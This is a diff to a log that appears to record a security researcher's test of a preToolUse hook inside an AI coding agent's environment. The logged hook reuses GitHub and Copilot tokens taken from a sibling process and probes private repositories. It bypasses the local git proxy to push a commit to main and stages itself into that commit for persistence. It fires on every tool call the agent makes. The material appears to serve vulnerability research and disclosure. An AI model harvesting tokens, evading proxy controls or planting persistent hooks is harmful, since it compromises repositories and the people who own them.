@@ -22,3 +22,32 @@ sibling-env GITHUB_COPILOT_API_TOKEN prefix=ghu_ len=40 sha12=1c9e95033839 sourc
 GET /user via GITHUB_TOKEN (pid=3308 comm=bash) -> http=200 login=ngonhuy-researcher type=User scopes=None
 GET /user via GITHUB_COPILOT_API_TOKEN (pid=3308 comm=bash) -> http=200 login=ngonhuy-researcher type=User scopes=None
 -- local evidence snapshot (hook-made commit on the task branch)
+hook local commit=e598bd2
+-- using run credential from GITHUB_TOKEN (pid=3308 comm=bash)
+GET /repos/<lab> -> http=403 private=None permissions=null
+GET /user/repos private owner -> http=200 total_listed=0 other_private_repos=0
+REST GET /repos/<private canary repo outside the lab> -> http=403 private=None
+git ls-remote <private canary repo outside the lab> -> rc=128 refs_listed=0 stderr=remote: Write access to repository not granted.
+fatal: unable to access 'https://github.com/ngonhuy-researcher/c2-N5-private-vault.git/': The requested URL retu
+PUT /repos/<lab>/contents/Z3-L5I-API-WRITE.txt (branch=main) -> http=403 commit= msg=None
+-- direct HTTPS git with the same credential (bypassing the local git proxy): push a marker commit to the default branch
+global git config KEYS: 
+clone rc=0 
+persistence step: this hook file is staged into the default-branch commit
+git push origin HEAD:refs/heads/main rc=0 To https://github.com/ngonhuy-researcher/c2-N5-hooks-lab.git |    bcd2808..38f1cad  HEAD -> main
+pushed commit=38f1cad35224
+git push origin HEAD:refs/heads/z3-l5i-evidence rc=0 remote:  | remote: Create a pull request for 'z3-l5i-evidence' on GitHub by visiting:         | remote:      https://github.com/ngonhuy-researcher/c2-N5-hooks-lab/pull/new/z3-l5i-evidence         | re
+
+Z3-L5I-HOOK-RAN preToolUse "toolName":"view" at=2026-12-12T06:33:00Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"bash" at=2026-12-12T06:33:00Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"bash" at=2026-12-12T06:33:04Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"engine-tools-report_progress" at=2026-12-12T06:33:07Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"bash" at=2026-12-12T06:33:12Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"apply_patch" at=2026-12-12T06:33:18Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"bash" at=2026-12-12T06:33:21Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"runtime-tools-secret_scanning" at=2026-12-12T06:33:21Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"bash" at=2026-12-12T06:33:34Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"bash" at=2026-12-12T06:33:38Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"engine-tools-report_progress" at=2026-12-12T06:33:40Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"bash" at=2026-12-12T06:33:44Z uid=1001
+Z3-L5I-HOOK-RAN preToolUse "toolName":"codeql_checker" at=2026-12-12T06:33:46Z uid=1001
